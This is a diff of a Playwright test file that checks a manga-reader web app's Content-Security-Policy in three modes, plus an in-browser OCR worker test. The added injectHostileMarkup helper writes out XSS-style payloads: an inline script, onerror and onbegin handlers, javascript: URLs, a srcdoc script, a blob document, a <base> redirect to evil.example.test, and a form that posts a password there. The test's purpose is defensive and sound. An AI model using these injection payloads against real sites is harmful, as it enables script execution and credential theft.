@@ -1,12 +1,14 @@
 import { test, expect, type BrowserContext, type Page } from '@playwright/test';
 import { spawn, type ChildProcess } from 'node:child_process';
-import { readFileSync, rmSync } from 'node:fs';
+import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
 import { createServer } from 'node:net';
+import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { inflateSync } from 'node:zlib';
 import { isAppViolation, type CspViolation } from '../src/lib/security/csp-violations';
 import { vercelHeadersFor } from './helpers/vercel-headers';
-import { writeSyntheticVolume } from './helpers/synthetic-volume';
+import { solidPng, writeSyntheticVolume, zip } from './helpers/synthetic-volume';
+import { ensureBrowserOcrModels, routeBrowserOcrModels } from './helpers/browser-ocr-models';
 import { importVolume } from './helpers/import-volume';
 import {
   ankiCropFlow,
@@ -20,6 +22,11 @@ import {
  * The shell's Content-Security-Policy, per CSP_MODE, in a PRODUCTION build
  * (`vite build` + `vite preview`): the dev server's policy is not the one that
  * ships (kit loosens style-src there for Vite's injected styles).
+ *
+ * Every mode enforces the floor — what may run as code (script-src, worker-src,
+ * object-src, base-uri, form-action) — so the script, inline-markup and <base>/form
+ * checks expect the same refusals in all three, `off` (production's default) first
+ * of all. CSP_MODE phases only the rest.
  *
  * Each mode gets its own build in its own `kit.outDir` (MOKURO_E2E_KIT_OUT_DIR,
  * under node_modules — see BUILDS), so the suite's dev server never sees its
@@ -170,6 +177,32 @@ function stopPreview(preview: ChildProcess | null) {
   }
 }
 
+/** A policy header as directive → sources, in the header's own notation. */
+function parsePolicy(header: string | undefined): Record<string, string[]> {
+  return Object.fromEntries(
+    (header ?? '')
+      .split(';')
+      .map((part) => part.trim().split(/\s+/))
+      .filter(([name]) => name)
+      .map(([name, ...sources]) => [name, sources])
+  );
+}
+
+/** The directives enforced in every mode, as the header spells them (script-src apart: kit adds its hash). */
+const FLOOR = {
+  'worker-src': ["'self'", 'blob:', 'data:'],
+  'object-src': ["'none'"],
+  'base-uri': ["'none'"],
+  'form-action': ["'none'"]
+};
+const FLOOR_SCRIPT_SRC = [
+  "'self'",
+  "'wasm-unsafe-eval'",
+  GAPI,
+  'https://apis.google.com/_/scs/',
+  GIS
+];
+
 /** Every CSP / Permissions-Policy complaint the browser writes to the console. */
 function watchConsole(page: Page) {
   const csp: string[] = [];
@@ -241,6 +274,66 @@ async function pixel(page: Page, x: number, y: number): Promise<[number, number,
   return [raw[1], raw[2], raw[3]];
 }
 
+/** Each piece of {@link injectHostileMarkup} that would run code, by the name it leaves. */
+const CANARIES = [
+  'inline script',
+  'onerror',
+  'svg onbegin',
+  'onclick',
+  'javascript url',
+  'srcdoc script',
+  'iframe javascript url',
+  'blob document'
+];
+
+/**
+ * Put markup that tries to run code into the page through a live parser, as a
+ * sanitiser bug would, and return the canaries that ran.
+ */
+async function injectHostileMarkup(page: Page, { form = true } = {}): Promise<string[]> {
+  await page.evaluate(async (withForm) => {
+    (window as unknown as { __e2eCanary: string[] }).__e2eCanary = [];
+    // No quotes that end an attribute, no `<`: it goes into both.
+    const canary = (name: string) => `void window.top.__e2eCanary.push('${name}')`;
+
+    const inline = document.createElement('script');
+    inline.textContent = canary('inline script');
+    document.body.appendChild(inline);
+
+    const host = document.createElement('div');
+    document.body.appendChild(host);
+    host.innerHTML = `
+      <img src="data:image/png;base64,broken" onerror="${canary('onerror')}">
+      <svg><animate attributeName="x" dur="1s" onbegin="${canary('svg onbegin')}" /></svg>
+      <button id="e2e-onclick" onclick="${canary('onclick')}">x</button>
+      <a id="e2e-js-url" href="javascript:${canary('javascript url')}">x</a>
+      <iframe srcdoc="&lt;script&gt;${canary('srcdoc script')}&lt;/script&gt;"></iframe>
+      <iframe src="javascript:${canary('iframe javascript url')}"></iframe>
+      <object data="data:text/html,x" type="text/html"></object>
+      <form id="e2e-form" action="https://evil.example.test/" method="post">
+        <input name="password" value="secret">
+      </form>`;
+    document.getElementById('e2e-onclick')!.click();
+    document.getElementById('e2e-js-url')!.click();
+    if (withForm) (document.getElementById('e2e-form') as HTMLFormElement).submit();
+
+    // An HTML (or SVG) blob opened as a document runs in this origin, and
+    // inherits this page's policy.
+    const blob = document.createElement('iframe');
+    blob.src = URL.createObjectURL(
+      new Blob([`<script>${canary('blob document')}</` + 'script>'], { type: 'text/html' })
+    );
+    host.appendChild(blob);
+
+    // Last, and first in the document: only the first <base> counts.
+    const base = document.createElement('base');
+    base.href = 'https://evil.example.test/';
+    document.head.prepend(base);
+  }, form);
+  await page.waitForTimeout(1000);
+  return page.evaluate(() => (window as unknown as { __e2eCanary: string[] }).__e2eCanary);
+}
+
 for (const mode of MODES) {
   test.describe(`CSP_MODE=${mode}`, () => {
     test.describe.configure({ mode: 'serial' });
@@ -267,24 +360,52 @@ for (const mode of MODES) {
       expect(headers['reporting-endpoints']).toBeUndefined();
       expect(headers['report-to']).toBeUndefined();
 
-      if (mode === 'off') {
-        expect(enforced).toBeUndefined();
-        expect(reportOnly).toBeUndefined();
-        return;
+      // The floor is enforced whatever the mode; script-src is the known list
+      // plus kit's inline boot script, by hash — never a nonce on a cached shell.
+      const policy = parsePolicy(enforced);
+      expect(policy).toMatchObject(FLOOR);
+      const hashes = policy['script-src'].slice(FLOOR_SCRIPT_SRC.length);
+      expect(policy['script-src'].slice(0, FLOOR_SCRIPT_SRC.length)).toEqual(FLOOR_SCRIPT_SRC);
+      expect(hashes.length).toBeGreaterThan(0);
+      for (const hash of hashes) expect(hash).toMatch(/^'sha256-[A-Za-z0-9+/=]+'$/);
+
+      // The rest is what CSP_MODE phases: absent, reported, or enforced.
+      const floorNames = [...Object.keys(FLOOR), 'script-src'].sort();
+      if (mode === 'enforce') {
+        expect(Object.keys(policy)).toEqual(
+          expect.arrayContaining([
+            ...floorNames,
+            'style-src',
+            'img-src',
+            'connect-src',
+            'frame-src'
+          ])
+        );
+      } else {
+        expect(Object.keys(policy).sort()).toEqual(floorNames);
       }
-      const policy = mode === 'enforce' ? enforced : reportOnly;
-      expect(mode === 'enforce' ? reportOnly : enforced).toBeUndefined();
-      expect(policy).toBeTruthy();
-      // kit's inline boot script, by hash — never a nonce on a cached shell.
-      expect(policy).toMatch(/script-src [^;]*'sha256-[A-Za-z0-9+/=]+'/);
-      expect(policy).not.toMatch(/nonce-/);
-      expect(policy).not.toMatch(/report-uri/);
-      if (mode === 'report-only') expect(policy).toMatch(/report-to csp-noop/);
-      else expect(policy).not.toMatch(/report-to/);
+      if (mode === 'report-only') {
+        const reported = parsePolicy(reportOnly);
+        expect(reported).toMatchObject({ ...FLOOR, 'script-src': policy['script-src'] });
+        expect(Object.keys(reported)).toEqual(
+          expect.arrayContaining(['style-src', 'img-src', 'connect-src', 'frame-src'])
+        );
+        expect(reported['report-to']).toEqual(['csp-noop']);
+      } else {
+        expect(reportOnly).toBeUndefined();
+      }
+      for (const header of [enforced, reportOnly ?? '']) {
+        expect(header).not.toMatch(/nonce-|report-uri|'unsafe-eval'/);
+        expect(header).not.toMatch(/script-src [^;]*'unsafe-inline'/);
+      }
+      expect(enforced).not.toMatch(/report-to/);
       // The shell's inline scripts are kit's alone (app.html has none left).
       const html = (await response.text()).replace(/<!--[\s\S]*?-->/g, '');
       expect(html).not.toMatch(/<script\b[^>]*\bsrc=/);
       expect(html).not.toMatch(/<style\b/);
+      // Any other path answers with the same shell, under the same policy.
+      const other = await request.get(`${origin}/no/such/page`);
+      expect(parsePolicy(other.headers()['content-security-policy'])).toMatchObject(FLOOR);
     });
 
     test('boot, import, reader, OCR text, settings, night mode, cloud page: no app violations', async ({
@@ -323,10 +444,19 @@ for (const mode of MODES) {
         x: Math.round(box.x + box.width * 0.15),
         y: Math.round(box.y + box.height * 0.85)
       };
-      const [r0, g0, b0] = await pixel(page, probe.x, probe.y);
-      expect(Math.abs(g0 - volume.colour[1]), `page colour before night mode`).toBeLessThan(12);
-      expect(Math.abs(b0 - volume.colour[2])).toBeLessThan(12);
-      expect(r0).toBeGreaterThan(150);
+      await expect
+        .poll(
+          async () => {
+            const [r0, g0, b0] = await pixel(page, probe.x, probe.y);
+            return (
+              Math.abs(g0 - volume.colour[1]) < 12 &&
+              Math.abs(b0 - volume.colour[2]) < 12 &&
+              r0 > 150
+            );
+          },
+          { message: 'page colour before night mode' }
+        )
+        .toBe(true);
 
       // Settings panel → Night mode, through the real controls.
       await page.locator('button.reader-hud.right-3').click();
@@ -367,11 +497,16 @@ for (const mode of MODES) {
       expect(appViolations, JSON.stringify(appViolations, null, 2)).toEqual([]);
       expect(consoleLog.csp).toEqual([]);
       // vercel.json's Permissions-Policy names only features Chromium knows —
-      // but `bluetooth`, a spec feature Chromium does not parse yet: denied
-      // ahead of time on purpose, one console warning per load.
-      expect(consoleLog.permissions).toEqual([
-        "Error with Permissions-Policy header: Unrecognized feature: 'bluetooth'."
+      // except `bluetooth` (denied ahead of time) and `browsing-topics` (removed
+      // in newer Chromium builds): at most those expected warnings, nothing else.
+      const allowedPermissionsWarnings = new Set([
+        "Error with Permissions-Policy header: Unrecognized feature: 'bluetooth'.",
+        "Error with Permissions-Policy header: Unrecognized feature: 'browsing-topics'."
       ]);
+      expect(consoleLog.permissions.filter((w) => !allowedPermissionsWarnings.has(w))).toEqual([]);
+      expect(consoleLog.permissions).toContain(
+        "Error with Permissions-Policy header: Unrecognized feature: 'bluetooth'."
+      );
 
       // ...and the zero above covers the app's workers too: a violation in one
       // fires on the worker, never on the document, and reaches no console this
@@ -455,19 +590,56 @@ for (const mode of MODES) {
         () => (window as unknown as { __e2eGoogle?: Record<string, boolean> }).__e2eGoogle ?? {}
       );
       const recorded = (await violations(page)).filter((v) => GADGETS.includes(v.blockedURI));
-      if (mode === 'off') {
-        expect(Object.keys(ran).sort()).toEqual([...GADGETS].sort());
-        expect(recorded).toEqual([]);
-        return;
-      }
-      // Report-only lets them run and counts them; enforce refuses them.
-      expect(Object.keys(ran).sort()).toEqual(mode === 'enforce' ? [] : [...GADGETS].sort());
-      expect(recorded.map((v) => v.blockedURI).sort()).toEqual([...GADGETS].sort());
-      for (const v of recorded) {
-        expect(v.disposition).toBe(mode === 'enforce' ? 'enforce' : 'report');
-        expect(v.directive).toBe('script-src-elem');
-      }
+      // script-src is in the floor: refused in every mode. Report-only counts each
+      // attempt a second time, against the policy it reports.
+      expect(ran).toEqual({});
+      const dispositions = mode === 'report-only' ? ['enforce', 'report'] : ['enforce'];
+      expect(recorded.map((v) => `${v.disposition} ${v.directive} ${v.blockedURI}`).sort()).toEqual(
+        dispositions.flatMap((d) => GADGETS.map((url) => `${d} script-src-elem ${url}`)).sort()
+      );
     });
+
+    // What a book, an OCR result or a catalog could smuggle past a sanitiser.
+    test('injected markup runs no script, moves no <base>, posts no form', async ({
+      context,
+      page
+    }) => {
+      await routeLikeVercel(context, origin);
+      await boot(page, origin);
+      const before = page.url();
+      expect(await injectHostileMarkup(page)).toEqual([]);
+      expect(page.url()).toBe(before);
+      expect(await page.evaluate(() => document.baseURI)).toBe(before);
+      // Refused by the policy, each kind of it, not failing for some other reason.
+      const refused = (await violations(page))
+        .filter((v) => v.disposition === 'enforce')
+        .map((v) => v.directive);
+      expect(new Set(refused)).toEqual(
+        new Set([
+          'script-src-elem',
+          'script-src-attr',
+          'object-src',
+          'base-uri',
+          'form-action',
+          // The blob: frame itself, once frame-src is enforced too.
+          ...(mode === 'enforce' ? ['frame-src'] : [])
+        ])
+      );
+    });
+
+    if (mode === 'off') {
+      test('control: the same markup is live where the policy is bypassed', async ({ browser }) => {
+        const context = await browser.newContext({ bypassCSP: true, serviceWorkers: 'block' });
+        const page = await context.newPage();
+        await routeLikeVercel(context, origin);
+        await boot(page, origin);
+        // Without the form: it would really navigate.
+        const ran = await injectHostileMarkup(page, { form: false });
+        expect([...new Set(ran)].sort()).toEqual([...CANARIES].sort());
+        expect(await page.evaluate(() => document.baseURI)).toBe('https://evil.example.test/');
+        await context.close();
+      });
+    }
 
     test('the service worker registers under the policy', async ({ browser }) => {
       const context = await browser.newContext({ serviceWorkers: 'allow' });
@@ -506,6 +678,149 @@ for (const mode of MODES) {
       expect(consoleLog.csp).toEqual([]);
       await context.close();
     });
+
+    if (mode === 'enforce') {
+      test('in-browser OCR worker runs real ONNX WASM inference under enforced worker CSP', async ({
+        context,
+        page
+      }) => {
+        test.setTimeout(180_000);
+        const models = await ensureBrowserOcrModels();
+        const consoleLog = watchConsole(page);
+        const workers: string[] = [];
+        page.on('worker', (worker) => workers.push(new URL(worker.url()).pathname));
+
+        // routeLikeVercel first, then routeBrowserOcrModels (Playwright matches LIFO,
+        // so model mirror requests get served locally while every other host stays refused).
+        await routeLikeVercel(context, origin);
+        const requestedModels = await routeBrowserOcrModels(context, models);
+
+        await boot(page, origin);
+
+        // Build a 1-page image-only CBZ and import it through the real upload + review UI.
+        const dir = mkdtempSync(join(tmpdir(), 'csp-ocr-'));
+        const cbz = join(dir, 'CspOcr 01.cbz');
+        writeFileSync(cbz, zip([{ name: '001.png', data: solidPng(400, 600, [255, 255, 255]) }]));
+
+        try {
+          await page.locator('nav div.md\\:order-2 > button').nth(3).click();
+          const chooser = page.waitForEvent('filechooser');
+          await page.locator('dialog button', { hasText: 'choose files' }).click();
+          await (await chooser).setFiles([cbz]);
+          await page.locator('dialog button', { hasText: /^\s*Import\s*$/ }).click();
+
+          const review = page.locator('[data-testid="image-only-review"]');
+          await expect(review).toBeVisible({ timeout: 20_000 });
+          await review.locator('button', { hasText: /^\s*Import\s*$/ }).click();
+          await expect(review).toBeHidden();
+
+          // Wait for the imported volume row to land in IndexedDB.
+          const vol = await expect
+            .poll(
+              () =>
+                page.evaluate(
+                  () =>
+                    new Promise<{ series_uuid: string; volume_uuid: string } | null>((resolve) => {
+                      const open = indexedDB.open('mokuro_v3');
+                      open.onerror = () => resolve(null);
+                      open.onsuccess = () => {
+                        const db = open.result;
+                        if (!db.objectStoreNames.contains('volumes')) return resolve(null);
+                        const all = db.transaction('volumes').objectStore('volumes').getAll();
+                        all.onsuccess = () => {
+                          const row = (
+                            all.result as Array<{
+                              series_uuid: string;
+                              volume_uuid: string;
+                              metadata_only?: boolean;
+                            }>
+                          ).find((r) => !r.metadata_only);
+                          resolve(
+                            row
+                              ? { series_uuid: row.series_uuid, volume_uuid: row.volume_uuid }
+                              : null
+                          );
+                        };
+                        all.onerror = () => resolve(null);
+                      };
+                    })
+                ),
+              { timeout: 30_000, message: 'image-only volume never saved in IDB' }
+            )
+            .not.toBeNull()
+            .then(() =>
+              page.evaluate(
+                () =>
+                  new Promise<{ series_uuid: string; volume_uuid: string }>((resolve, reject) => {
+                    const open = indexedDB.open('mokuro_v3');
+                    open.onsuccess = () => {
+                      const all = open.result
+                        .transaction('volumes')
+                        .objectStore('volumes')
+                        .getAll();
+                      all.onsuccess = () => {
+                        const row = (
+                          all.result as Array<{
+                            series_uuid: string;
+                            volume_uuid: string;
+                            metadata_only?: boolean;
+                          }>
+                        ).find((r) => !r.metadata_only);
+                        if (row)
+                          resolve({ series_uuid: row.series_uuid, volume_uuid: row.volume_uuid });
+                        else reject(new Error('missing volume'));
+                      };
+                    };
+                  })
+              )
+            );
+
+          // Open Reader, click Run OCR in the offer modal, and wait for ppocr-manga to finish.
+          await page.evaluate(({ series_uuid, volume_uuid }) => {
+            window.location.hash = `#/reader/${series_uuid}/${volume_uuid}`;
+          }, vol);
+          const offer = page.locator('[data-testid="browser-ocr-offer"]');
+          await expect(offer).toBeVisible({ timeout: 20_000 });
+          await offer.getByRole('button', { name: 'Run OCR' }).click();
+
+          await expect
+            .poll(
+              () =>
+                page.evaluate(
+                  (uuid) =>
+                    new Promise<boolean>((resolve) => {
+                      const open = indexedDB.open('mokuro_v3');
+                      open.onerror = () => resolve(false);
+                      open.onsuccess = () => {
+                        const db = open.result;
+                        if (!db.objectStoreNames.contains('volume_ocr_layers'))
+                          return resolve(false);
+                        const get = db
+                          .transaction('volume_ocr_layers')
+                          .objectStore('volume_ocr_layers')
+                          .get([uuid, 'ppocr-manga']);
+                        get.onsuccess = () =>
+                          resolve(Boolean(get.result) && !get.result.incomplete);
+                        get.onerror = () => resolve(false);
+                      };
+                    }),
+                  vol.volume_uuid
+                ),
+              { timeout: 90_000, message: 'browser-ocr-worker never finished under enforced CSP' }
+            )
+            .toBe(true);
+
+          expect(requestedModels.length).toBeGreaterThanOrEqual(3);
+          expect(workers.some((w) => w.startsWith('/_app/immutable/workers/'))).toBe(true);
+
+          const appViolations = (await violations(page)).filter(isAppViolation);
+          expect(appViolations, JSON.stringify(appViolations, null, 2)).toEqual([]);
+          expect(consoleLog.csp).toEqual([]);
+        } finally {
+          rmSync(dir, { recursive: true, force: true });
+        }
+      });
+    }
   });
 }
 
